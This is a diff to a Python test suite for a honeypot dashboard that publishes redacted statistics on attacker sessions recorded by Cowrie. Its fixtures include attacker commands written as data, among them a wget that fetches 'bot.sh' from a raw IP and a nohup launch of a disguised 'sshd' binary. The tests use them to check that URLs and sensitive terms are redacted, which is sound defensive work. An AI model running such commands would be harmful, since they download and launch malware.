@@ -184,6 +184,10 @@ def test_published_json_never_contains_ips_or_urls(aws):
     stats = json.loads(text)
     assert ["wget <url>", 4] in stats["all_time"]["commands"]
     assert ["nohup ./sshd 45.9.x.x 45.9.x.x &", 4] in stats["all_time"]["commands"]
+    # the latest-activity list is checked too, and never carries passwords
+    assert len(stats["latest"]) == 4
+    assert "nohup ./sshd 45.9.x.x 45.9.x.x &" in stats["latest"][0]["commands"]
+    assert all("password" not in e and "passwords" not in e for e in stats["latest"])
 
 
 def test_publish_writes_stats_json_for_the_browser(aws):
@@ -204,7 +208,7 @@ def test_publish_writes_stats_json_for_the_browser(aws):
     assert stats["per_day"] == [["2026-12-21", 2], ["2026-12-22", 2]]
 
 
-def test_publish_only_reads_counter_partitions(aws, monkeypatch):
+def test_publish_only_reads_counters_and_the_recent_list(aws, monkeypatch):
     s3, table = aws
     count_with_lambda(table, attack_events())  # also writes IP#, SESSION# items
     asked = []
@@ -217,7 +221,8 @@ def test_publish_only_reads_counter_partitions(aws, monkeypatch):
     monkeypatch.setattr(table, "scan", lambda **kw: pytest.fail("must not scan the table"))
 
     publish.publish(table, s3, SITE, first_day="2026-12-20", now=NOW)
-    assert all(pk == "TOTAL" or pk.startswith("DAY#") for pk in asked)
+    assert all(pk in ("TOTAL", "RECENT") or pk.startswith("DAY#") for pk in asked)
+    assert "RECENT" in asked
 
 
 def test_reads_every_page_of_a_big_partition(aws):
@@ -237,7 +242,9 @@ def test_local_preview_matches_the_lambdas(aws):
     from_lambda = publish.publish(table, s3, SITE, first_day="2026-12-20", now=NOW)
 
     total, days = publish.counters_from_events(events, COUNTRY)
-    assert publish.build_stats(total, days, NOW) == from_lambda
+    recent = publish.recent_from_events(events, COUNTRY)
+    assert publish.build_stats(total, days, NOW, recent_sessions=recent) == from_lambda
+    assert len(from_lambda["latest"]) == 4
 
 
 def test_lambda_handler(aws, monkeypatch):
@@ -261,3 +268,46 @@ def test_lambda_handler_uses_hidden_terms_setting(aws, monkeypatch):
     stats = json.loads(s3.get_object(Bucket=SITE, Key="stats.json")["Body"].read())
     assert stats["all_time"]["usernames"] == []
     assert stats["all_time"]["totals"]["login_attempts"] == 4  # counts are kept
+
+
+# --- latest activity ----------------------------------------------------------------
+
+def test_latest_entry_is_cleaned_before_publishing():
+    from decimal import Decimal  # what DynamoDB returns for numbers
+    entry = {"closed_at": "2026-12-22T10:01:00Z", "time": "2026-12-22T10:00:00Z",
+             "country": "France", "usernames": ["root", "acme-admin"],
+             "logins": Decimal(2), "login_ok": True, "attack_type": "malware download",
+             "n_commands": Decimal(12),
+             "commands": ["wget http://45.9.1.2/bot.sh", "grep -r acme /etc"]
+                         + [f"echo {i}" for i in range(10)],
+             "files": ["bot.sh", "acme.tgz"]}
+    out = publish.latest_entry(entry, hidden={"acme"})
+    assert out == {
+        "time": "2026-12-22T10:00:00Z", "country": "France",
+        "usernames": ["root", "[hidden]"], "logins": 2, "login_ok": True,
+        "attack_type": "malware download", "n_commands": 12,
+        "commands": ["wget <url>", "[hidden]"] + [f"echo {i}" for i in range(8)],
+        "files": ["bot.sh", "[hidden]"],
+    }
+    json.dumps(out)  # plain JSON types only
+
+
+def test_latest_list_is_newest_first_and_short(aws):
+    s3, table = aws
+    events = []
+    for i in range(12):
+        ip, sid, ts = f"185.220.101.{i}", f"s{i:02d}", f"2026-12-22T10:{i:02d}:"
+        events += [
+            {"eventid": "cowrie.session.connect", "session": sid, "src_ip": ip, "timestamp": ts + "00Z"},
+            {"eventid": "cowrie.command.input", "session": sid, "src_ip": ip,
+             "input": f"echo {i}", "timestamp": ts + "10Z"},
+            {"eventid": "cowrie.session.closed", "session": sid, "src_ip": ip, "timestamp": ts + "20Z"},
+        ]
+    count_with_lambda(table, events)
+    stats = publish.publish(table, s3, SITE, first_day="2026-12-20", now=NOW)
+    assert [e["commands"] for e in stats["latest"]] == [[f"echo {i}"] for i in range(11, 1, -1)]
+
+
+def test_no_sessions_yet_gives_an_empty_list(aws):
+    s3, table = aws
+    assert publish.publish(table, s3, SITE, first_day="2026-12-20", now=NOW)["latest"] == []
